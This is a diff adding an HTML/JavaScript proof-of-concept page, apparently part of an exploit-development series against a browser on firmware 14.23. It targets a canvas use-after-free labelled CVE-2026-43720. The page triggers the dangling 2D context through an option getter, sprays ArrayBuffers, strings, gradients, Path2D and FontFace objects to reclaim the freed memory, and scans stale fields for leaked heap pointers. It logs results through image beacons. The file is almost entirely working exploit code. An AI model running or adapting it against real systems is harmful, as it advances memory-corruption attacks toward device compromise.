@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>fw1423 f8: canvas UAF intermediate-object reclaim (CRASH_CLASS HIGH)</title>
+<style>body{font-family:monospace;font-size:11px;margin:8px;white-space:pre-wrap}</style>
+</head>
+<body>
+<pre id="out">f8: canvas UAF — intermediate-object reclaim + pre-spray baseline (CRASH_CLASS HIGH — one boot per run, cold)</pre>
+<script>
+'use strict';
+/*
+  f8-canvas-intermid.html — fw1423 family
+  Purpose: CVE-2026-43720 info-leak escalation on retail 14.23 — round 5.
+  -- prior art: f4/f5/f6 closed all same-type reclaim leak channels; f7
+     mapped 4 BMR-side SEGV channels + the D identity finding (2d slot
+     cleared, wrapper survives). The xref's remaining candidate: (b)
+     intermediate-object reclaim.
+  Hypotheses tested here:
+   P0 BASELINE: read the dangling context's fields BEFORE any spray —
+      a freed bmalloc block may carry free-list metadata (heap pointers);
+      stale-context reads at the wrong offsets could expose them.
+   P1-P5 RECLAIM: sentinel-write via inner, then spray a DIFFERENT object
+      type (ArrayBuffers / strings / gradients / Path2D / FontFace), then
+      read back. If the type lands on the freed block, its bytes (which
+      contain POINTERS) are reinterpreted as the readable doubles →
+      pointer-like values = the leak. If the sentinel survives, no reclaim.
+   P6 CONTROL: same-type context spray (alias must be found — sanity).
+  -- CRASH_CLASS HIGH: wrong-type reclaim can corrupt live structures;
+     GC during spray may traverse them. One boot per run, cold. Beacons
+     around every batch so a SEGV pinpoints the killer.
+  -- beacons: F8-<tag>, image form (serve.py capture)
+*/
+var O = document.getElementById('out');
+function say(s) {
+  O.textContent += '\n' + s;
+  try { new Image().src = '/beacon/F8-' + encodeURIComponent(s.slice(0, 400)) + '?d=' + Date.now(); } catch (e) {}
+}
+function bk(tag, d) { say('F8-' + tag + (d !== undefined ? '-' + String(d).slice(0, 800) : '')); }
+
+bk('START', navigator.userAgent);
+
+function f64hex(v) {
+  try {
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    return ((u[1] >>> 0).toString(16)).padStart(8, '0') + ((u[0] >>> 0).toString(16)).padStart(8, '0');
+  } catch(e) { return 'ERR'; }
+}
+
+function isPointerLike(v) {
+  if (typeof v !== 'number' || v !== v) return false;
+  var buf = new ArrayBuffer(8);
+  new Float64Array(buf)[0] = v;
+  var hi = new Uint32Array(buf)[1];
+  return (hi >= 0xFFFF8000 && hi < 0xFFFFFFFF) || (hi >= 0x7F000000 && hi <= 0x7FFFFFFF)
+      || (hi >= 0x00007F00 && hi <= 0x00007FFF);
+}
+
+function triggerUAF() {
+  var inner = null;
+  var cv = document.createElement('canvas');
+  cv.width = 64; cv.height = 64;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {
+    get: function() { inner = cv.getContext('2d'); return true; }
+  });
+  try { cv.getContext('bitmaprenderer', opts); } catch(e) {}
+  return {inner: inner, canvas: cv};
+}
+
+// Read the 13 raw-double fields of a context; return {fields, hex, ptrs}
+function readFields(ctx, label) {
+  var out = {fields: {}, hex: [], ptrs: []};
+  var names = ['lw','ml','ga','sb','sox','soy','ldo'];
+  var getters = {
+    lw: function(c){return c.lineWidth;}, ml: function(c){return c.miterLimit;},
+    ga: function(c){return c.globalAlpha;}, sb: function(c){return c.shadowBlur;},
+    sox: function(c){return c.shadowOffsetX;}, soy: function(c){return c.shadowOffsetY;},
+    ldo: function(c){return c.lineDashOffset;}
+  };
+  for (var i = 0; i < names.length; i++) {
+    try {
+      var v = getters[names[i]](ctx);
+      out.fields[names[i]] = v;
+      out.hex.push(names[i] + '=' + f64hex(v));
+      if (isPointerLike(v)) out.ptrs.push(names[i] + '=' + f64hex(v) + ' PTR!');
+    } catch(e) { out.hex.push(names[i] + '=ERR'); }
+  }
+  try {
+    var t = ctx.getTransform();
+    var tn = ['a','b','c','d','e','f'];
+    for (var j = 0; j < 6; j++) {
+      var tv = t[tn[j]];
+      out.fields['tx' + tn[j]] = tv;
+      out.hex.push('tx' + tn[j] + '=' + f64hex(tv));
+      if (isPointerLike(tv)) out.ptrs.push('tx' + tn[j] + '=' + f64hex(tv) + ' PTR!');
+    }
+  } catch(e) { out.hex.push('tx=ERR'); }
+  return out;
+}
+
+function reportRead(tag, r) {
+  bk(tag + '-HEX', r.hex.join(' '));
+  bk(tag + '-PTR', r.ptrs.length > 0 ? r.ptrs.join(' ') : 'no pointer-like values');
+}
+
+// ================================================================
+// PHASE 0: BASELINE — read before any spray (free-list / stale read)
+// ================================================================
+bk('P0-START', 'baseline read, no spray');
+var uaf0 = triggerUAF();
+if (!uaf0.inner) {
+  bk('P0-FAIL', 'no inner');
+} else {
+  bk('P0-PRE', 'trigger done, reading immediately');
+  var r0 = readFields(uaf0.inner, 'P0-t0');
+  reportRead('P0-t0', r0);
+  // delayed reads (allocator/GC activity in between)
+  setTimeout(function() {
+    try {
+      var r1 = readFields(uaf0.inner, 'P0-t50');
+      reportRead('P0-t50', r1);
+    } catch(e) { bk('P0-t50', 'ERR:' + e.message.slice(0,40)); }
+    setTimeout(function() {
+      try {
+        var r2 = readFields(uaf0.inner, 'P0-t200');
+        reportRead('P0-t200', r2);
+      } catch(e) { bk('P0-t200', 'ERR:' + e.message.slice(0,40)); }
+      // GC pressure then read
+      try {
+        var junk = [];
+        for (var i = 0; i < 2000; i++) junk.push({a: i, b: [i, i+1]});
+        junk = null;
+        if (window.gc) window.gc();
+        var r3 = readFields(uaf0.inner, 'P0-gc');
+        reportRead('P0-gc', r3);
+      } catch(e) { bk('P0-gc', 'ERR:' + e.message.slice(0,40)); }
+      bk('P0-DONE', 'survived');
+      phase1();
+    }, 150);
+  }, 50);
+}
+
+function phase1() {
+// ================================================================
+// PHASE 1: ArrayBuffer reclaim (sizes 256/512/1024/2048)
+// ================================================================
+bk('P1-START', 'ArrayBuffer reclaim');
+var SIZES = [256, 512, 1024, 2048];
+var sizeIdx = 0;
+
+function p1batch() {
+  if (sizeIdx >= SIZES.length) { bk('P1-DONE', 'survived'); phase2(); return; }
+  var sz = SIZES[sizeIdx];
+  var uaf = triggerUAF();
+  if (!uaf.inner) { bk('P1-sz' + sz, 'no inner'); sizeIdx++; p1batch(); return; }
+  var SENT = 1000 + sizeIdx;
+  try { uaf.inner.lineWidth = SENT; } catch(e) {}
+  var absorbed = [];
+  try {
+    for (var i = 0; i < 200; i++) {
+      var ab = new ArrayBuffer(sz);
+      new Uint8Array(ab)[0] = 0xAB;  // marker byte
+      absorbed.push(ab);
+    }
+  } catch(e) { bk('P1-sz' + sz + '-spray', 'ERR:' + e.message.slice(0,40)); }
+  var r = readFields(uaf.inner, 'P1-sz' + sz);
+  var sentinelGone = (r.fields.lw !== SENT);
+  bk('P1-sz' + sz, 'sentinel=' + SENT + ' readback=' + r.fields.lw + ' sentinelGone=' + sentinelGone);
+  reportRead('P1-sz' + sz, r);
+  absorbed = null;
+  sizeIdx++;
+  setTimeout(p1batch, 30);
+}
+p1batch();
+}
+
+function phase2() {
+// ================================================================
+// PHASE 2: String reclaim (long unique strings)
+// ================================================================
+bk('P2-START', 'string reclaim');
+var uaf = triggerUAF();
+if (!uaf.inner) {
+  bk('P2-FAIL', 'no inner'); phase3(); return;
+}
+var SENT = 2001;
+try { uaf.inner.lineWidth = SENT; } catch(e) {}
+var strs = [];
+try {
+  for (var i = 0; i < 200; i++) {
+    var s = 'STRMARK' + i + '_';
+    while (s.length < 4096) s += s + i;
+    strs.push(s);
+  }
+} catch(e) { bk('P2-spray', 'ERR:' + e.message.slice(0,40)); }
+var r = readFields(uaf.inner, 'P2');
+bk('P2', 'sentinel=' + SENT + ' readback=' + r.fields.lw + ' sentinelGone=' + (r.fields.lw !== SENT));
+reportRead('P2', r);
+strs = null;
+bk('P2-DONE', 'survived');
+phase3();
+}
+
+function phase3() {
+// ================================================================
+// PHASE 3: CanvasGradient reclaim
+// ================================================================
+bk('P3-START', 'gradient reclaim');
+var uaf = triggerUAF();
+if (!uaf.inner) {
+  bk('P3-FAIL', 'no inner'); phase4(); return;
+}
+var SENT = 3001;
+try { uaf.inner.lineWidth = SENT; } catch(e) {}
+var helper = document.createElement('canvas');
+helper.width = 64; helper.height = 64;
+var hctx = helper.getContext('2d');
+var grads = [];
+try {
+  for (var i = 0; i < 200; i++) {
+    grads.push(hctx.createLinearGradient(0, 0, 64, 64));
+  }
+} catch(e) { bk('P3-spray', 'ERR:' + e.message.slice(0,40)); }
+var r = readFields(uaf.inner, 'P3');
+bk('P3', 'sentinel=' + SENT + ' readback=' + r.fields.lw + ' sentinelGone=' + (r.fields.lw !== SENT));
+reportRead('P3', r);
+grads = null;
+bk('P3-DONE', 'survived');
+phase4();
+}
+
+function phase4() {
+// ================================================================
+// PHASE 4: Path2D reclaim (if available)
+// ================================================================
+bk('P4-START', 'Path2D reclaim');
+if (typeof Path2D !== 'function') {
+  bk('P4-SKIP', 'no Path2D'); phase5(); return;
+}
+var uaf = triggerUAF();
+if (!uaf.inner) {
+  bk('P4-FAIL', 'no inner'); phase5(); return;
+}
+var SENT = 4001;
+try { uaf.inner.lineWidth = SENT; } catch(e) {}
+var paths = [];
+try {
+  for (var i = 0; i < 200; i++) {
+    var p = new Path2D();
+    p.rect(0, 0, 64, 64);
+    p.moveTo(0, 0); p.lineTo(64, 64);
+    paths.push(p);
+  }
+} catch(e) { bk('P4-spray', 'ERR:' + e.message.slice(0,40)); }
+var r = readFields(uaf.inner, 'P4');
+bk('P4', 'sentinel=' + SENT + ' readback=' + r.fields.lw + ' sentinelGone=' + (r.fields.lw !== SENT));
+reportRead('P4', r);
+paths = null;
+bk('P4-DONE', 'survived');
+phase5();
+}
+
+function phase5() {
+// ================================================================
+// PHASE 5: FontFace reclaim (if available)
+// ================================================================
+bk('P5-START', 'FontFace reclaim');
+if (typeof FontFace !== 'function') {
+  bk('P5-SKIP', 'no FontFace'); phase6(); return;
+}
+var uaf = triggerUAF();
+if (!uaf.inner) {
+  bk('P5-FAIL', 'no inner'); phase6(); return;
+}
+var SENT = 5001;
+try { uaf.inner.lineWidth = SENT; } catch(e) {}
+var faces = [];
+try {
+  for (var i = 0; i < 200; i++) {
+    faces.push(new FontFace('f' + i, 'url(data:font/woff2;base64,AAAC)'));
+  }
+} catch(e) { bk('P5-spray', 'ERR:' + e.message.slice(0,40)); }
+var r = readFields(uaf.inner, 'P5');
+bk('P5', 'sentinel=' + SENT + ' readback=' + r.fields.lw + ' sentinelGone=' + (r.fields.lw !== SENT));
+reportRead('P5', r);
+faces = null;
+bk('P5-DONE', 'survived');
+phase6();
+}
+
+function phase6() {
+// ================================================================
+// PHASE 6: CONTROL — same-type context spray (alias must be found)
+// ================================================================
+bk('P6-START', 'control: context spray');
+var uaf = triggerUAF();
+if (!uaf.inner) {
+  bk('P6-FAIL', 'no inner'); bk('DONE', 'all phases complete'); return;
+}
+var SENT = 6001;
+try { uaf.inner.lineWidth = SENT; } catch(e) {}
+var spray = [];
+for (var i = 0; i < 200; i++) {
+  var c = document.createElement('canvas');
+  c.width = 1; c.height = 1;
+  var ctx = c.getContext('2d');
+  if (ctx) spray.push(ctx);
+}
+var alias = -1;
+for (var i = 0; i < spray.length; i++) {
+  if (spray[i].lineWidth === SENT) { alias = i; break; }
+}
+bk('P6', 'alias=' + (alias >= 0 ? 'spray[' + alias + ']' : 'NONE'));
+if (alias >= 0) {
+  var r = readFields(spray[alias], 'P6-alias');
+  reportRead('P6-alias', r);
+}
+bk('DONE', 'all phases complete');
+}
+</script>
+</body>
+</html>
